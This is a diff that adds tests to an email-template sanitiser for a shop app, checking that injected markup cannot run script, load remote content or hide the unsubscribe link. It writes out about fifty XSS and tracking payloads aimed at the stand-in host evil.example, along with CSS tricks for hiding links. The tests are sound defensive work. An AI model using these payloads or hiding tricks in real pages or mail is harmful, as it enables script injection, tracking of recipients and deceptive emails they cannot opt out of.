@@ -969,3 +969,234 @@ test("the panel renders in all three languages and previews in a sandboxed frame
     dom.window.close();
   }
 });
+
+test("no markup can run script or load remote content, whatever the tokeniser is fed", () => {
+  const link =
+    '<a href="{{product_url}}">View</a><a href="{{unsubscribe_url}}">Stop</a>';
+  const attacks = [
+    "<script>alert(1)</script>",
+    "<SCRIPT SRC=//evil.example/x.js></SCRIPT>",
+    "<scr<script>ipt>alert(1)</scr</script>ipt>",
+    '<img src=x onerror="alert(1)">',
+    '<img src="https://evil.example/pixel.gif">',
+    '<img src="https://cdn.shopify.com.evil.example/s/files/a.png">',
+    '<img src="https://cdn.shopify.com/s/files/../../x?u={{unsubscribe_url}}">',
+    '<img src="//evil.example/p.gif">',
+    '<img srcset="https://evil.example/p.gif 1x" src="">',
+    '<a href="javascript:alert(1)">x</a>',
+    '<a href="&#106;avascript:alert(1)">x</a>',
+    '<a href="java\tscript:alert(1)">x</a>',
+    '<a href="data:text/html,<script>alert(1)</script>">x</a>',
+    '<a href="vbscript:x">x</a>',
+    '<a href="https://ok.example/" onclick="alert(1)">x</a>',
+    '<a href="https://evil.example/?u={{unsubscribe_url}}">x</a>',
+    '<div style="background:url(https://evil.example/p.gif)">x</div>',
+    "<div style=\"background-image:url('https://evil.example/p.gif')\">x</div>",
+    '<div style="background:u\\72l(https://evil.example/p.gif)">x</div>',
+    '<div style="width:expression(alert(1))">x</div>',
+    '<div style="font-family:x;}body{background:url(//evil.example)}">x</div>',
+    "<style>@import url(https://evil.example/a.css);</style>",
+    '<link rel="stylesheet" href="https://evil.example/a.css">',
+    '<meta http-equiv="refresh" content="0;url=https://evil.example">',
+    '<base href="https://evil.example/">',
+    '<iframe src="https://evil.example"></iframe>',
+    '<object data="https://evil.example"></object><embed src="https://evil.example">',
+    '<svg onload="alert(1)"><image href="https://evil.example/p.gif"/></svg>',
+    "<math><mtext><script>alert(1)</script></mtext></math>",
+    '<table background="https://evil.example/p.gif"><tr><td>x</td></tr></table>',
+    '<body background="https://evil.example/p.gif" onload="alert(1)">x</body>',
+    '<video poster="https://evil.example/p.gif" src="https://evil.example/v"></video>',
+    '<audio src="https://evil.example/a"></audio>',
+    '<form action="https://evil.example"><input name="q"><button>go</button></form>',
+    '<p title="x" onmouseover=alert(1)>x</p>',
+    '<p style="x" ONCLICK = "alert(1)">x</p>',
+    "<p/onclick=alert(1)>x</p>",
+    '<a href="https://ok.example/"\nonclick=alert(1)>x</a>',
+    "<!--><script>alert(1)</script>-->",
+    "<![CDATA[<script>alert(1)</script>]]>",
+    "<?xml-stylesheet href='https://evil.example/a.css'?>",
+    '<img src="https://cdn.shopify.com/s/files/a.png" lowsrc="https://evil.example/p.gif" dynsrc="https://evil.example/p.gif">',
+    '<div style="list-style-image:url(https://evil.example/p.gif)">x</div>',
+    "<p>&lt;script&gt;alert(1)&lt;/script&gt;</p>",
+    "<p>{{items}}</p><p>{{ nonsense }}</p>",
+    '<a href="{{product_url}}" style="color:red" href="https://evil.example/">x</a>',
+    "<xmp><script>alert(1)</script></xmp>",
+    '<noscript><p title="</noscript><img src=x onerror=alert(1)>"></noscript>',
+    "<textarea></textarea><script>alert(1)</script>",
+    '<a href="https://user:pass@evil.example/">x</a>',
+    '<p>unterminated <a href="https://ok.example/',
+  ];
+  for (const attack of [...attacks, attacks.join("")]) {
+    const { html } = sanitize(link + attack, "restock", shop);
+    // Nothing executable, in any spelling.
+    assert.doesNotMatch(
+      html,
+      /<\s*(script|style|iframe|object|embed|link|meta|base|svg|math|form|input|button|video|audio|textarea)\b/i,
+      attack,
+    );
+    assert.doesNotMatch(html, /\son[a-z]+\s*=/i, attack);
+    assert.doesNotMatch(html, /javascript:|vbscript:|data:/i, attack);
+    assert.doesNotMatch(html, /url\s*\(|expression|@import|u\\72l/i, attack);
+    // Every tag is on the allowlist and every attribute value is quoted.
+    for (const [tag] of html.matchAll(/<[^>]*>/g))
+      assert.match(
+        tag,
+        /^<\/?[a-z0-9]+( [a-z]+="[^"<>]*")*>$/,
+        attack + " => " + tag,
+      );
+    // The only remote loads possible are images, and only the shop's own.
+    for (const [, src] of html.matchAll(/ src="([^"]*)"/g))
+      assert.match(
+        src,
+        /^https:\/\/(cdn\.shopify\.com\/s\/files\/|demo\.myshopify\.com\/cdn\/)/,
+        attack,
+      );
+    assert.doesNotMatch(
+      html,
+      /srcset|lowsrc|dynsrc|background=|poster=/,
+      attack,
+    );
+    // Links are https or mailto, or exactly a URL placeholder.
+    for (const [, href] of html.matchAll(/ href="([^"]*)"/g))
+      assert.match(
+        href,
+        /^(https:\/\/[^@]*$|mailto:|\{\{(product_url|unsubscribe_url)\}\}$)/,
+        attack,
+      );
+    // The required links survive whatever follows them.
+    assert.deepEqual(missing(html, "restock"), [], attack);
+    // And the filled message still carries the real unsubscribe address.
+    const sent = render(html, "", shop, "restock", "en", {
+      title: '<img src=x onerror="alert(1)">',
+      variantLink: "https://demo.example/products/hat?variant=1",
+      forget: "https://test.invalid/forget/abc",
+    }).html;
+    assert.match(sent, /href="https:\/\/test\.invalid\/forget\/abc"/);
+    assert.doesNotMatch(sent, /<img src=x/);
+  }
+});
+
+test("the unsubscribe link cannot be shrunk, collapsed or made see-through", () => {
+  const base = '<a href="{{product_url}}">View</a>';
+  const stop = '<a href="{{unsubscribe_url}}">Unsubscribe</a>';
+  const hides = [
+    ["font-size:0", "div"],
+    ["font-size:0px", "div"],
+    ["font-size:+0px", "div"],
+    ["font-size:calc(0px)", "div"],
+    ["font-size:min(0px,1px)", "div"],
+    ["font-size:clamp(0px,0px,0px)", "div"],
+    ["font-size:1px", "div"],
+    ["font-size:.1em", "div"],
+    ["font-size:5%", "div"],
+    ["font-size:0vw", "div"],
+    ["line-height:0", "div"],
+    ["line-height:calc(0)", "div"],
+    ["height:0", "div"],
+    ["height:calc(0px)", "div"],
+    ["max-width:0", "div"],
+    ["width:0", "div"],
+    ["display:none", "div"],
+    ["visibility:hidden", "div"],
+    ["opacity:0", "div"],
+    ["overflow:hidden", "div"],
+    ["position:absolute", "div"],
+    ["text-indent:-9999px", "div"],
+    ["margin-left:-9999px", "div"],
+    ["letter-spacing:-1em", "div"],
+    ["color:transparent", "div"],
+    ["color:rgba(0,0,0,0)", "div"],
+    ["color:rgb(0,0,0,0)", "div"],
+    ["color:hsla(0,0%,0%,0)", "div"],
+    ["color:#0000", "div"],
+    ["color:#00000000", "div"],
+    ["clip:rect(0,0,0,0)", "div"],
+    ["transform:scale(0)", "div"],
+    ["mso-hide:all", "div"],
+  ];
+  for (const [style, tag] of hides) {
+    const { html, removed } = sanitize(
+      `${base}<${tag} style="${style}">${stop}</${tag}>`,
+      "restock",
+      shop,
+    );
+    assert.doesNotMatch(html, /style=/, style);
+    assert.ok(removed.includes("style_removed"), style);
+    assert.deepEqual(missing(html, "restock"), [], style);
+  }
+  // Ordinary styling is kept exactly.
+  const kept =
+    "font-size:14px;line-height:1.5;color:#555;width:100%;max-width:600px;border:1px solid #ddd;color:rgb(10,20,30);padding:8px 0 !important";
+  assert.ok(
+    sanitize(`<div style="${kept}">x</div>`, "restock", shop).html.includes(
+      `style="${kept}"`,
+    ),
+  );
+  // Attribute colours cannot be see-through either.
+  assert.doesNotMatch(
+    sanitize(
+      '<font color="#0000">a</font><font color="transparent">b</font><td bgcolor="#11223344">c</td>',
+      "restock",
+      shop,
+    ).html,
+    /color=/,
+  );
+  // Nesting relative sizes cannot shrink the text out of sight.
+  const depth = 12;
+  for (const [open, close] of [
+    ["<small>", "</small>"],
+    ["<sub>", "</sub>"],
+    ['<span style="font-size:70%">', "</span>"],
+    ['<div style="font-size:.7em">', "</div>"],
+    ['<small style="font-size:90%">', "</small>"],
+  ]) {
+    const { html } = sanitize(
+      base + open.repeat(depth) + stop + close.repeat(depth),
+      "restock",
+      shop,
+    );
+    let scale = 1;
+    for (const [tag] of html
+      .slice(0, html.indexOf("{{unsubscribe_url}}"))
+      .matchAll(/<[^/][^>]*>/g)) {
+      const size = /font-size:([\d.]+)(em|%)/.exec(tag);
+      if (size) scale *= Number(size[1]) / (size[2] === "%" ? 100 : 1);
+      else if (/^<(small|sub|sup)\b/.test(tag)) scale *= 0.83;
+    }
+    assert.ok(scale >= 0.6, open + " leaves " + scale);
+    assert.deepEqual(missing(html, "restock"), [], open);
+  }
+  // An absolute size starts again from a readable base.
+  assert.match(
+    sanitize(
+      '<div style="font-size:70%"><div style="font-size:14px"><span style="font-size:70%">x</span></div></div>',
+      "restock",
+      shop,
+    ).html,
+    /font-size:70%.*font-size:14px.*font-size:70%/,
+  );
+  // A link with nothing to click does not count as the required link.
+  for (const empty of [
+    '<a href="{{unsubscribe_url}}"></a>',
+    '<a href="{{unsubscribe_url}}"> &nbsp; </a>',
+    '<a href="{{unsubscribe_url}}"><span></span></a>',
+    '<!-- <a href="{{unsubscribe_url}}">Stop</a> -->',
+    '<script><a href="{{unsubscribe_url}}">Stop</a></script>',
+    '<a href="https://evil.example/">{{unsubscribe_url}}</a>',
+    '<a title="{{unsubscribe_url}}" href="https://evil.example/">Stop</a>',
+  ])
+    assert.deepEqual(
+      missing(sanitize(base + empty, "restock", shop).html, "restock"),
+      ["unsubscribe_url"],
+      empty,
+    );
+  // The manage block of an order mail is equally required.
+  assert.deepEqual(
+    missing(
+      sanitize("<p>{{order_name}} {{ship_date}} {{items}}</p>", "delay", shop)
+        .html,
+      "delay",
+    ),
+    ["manage"],
+  );
+});
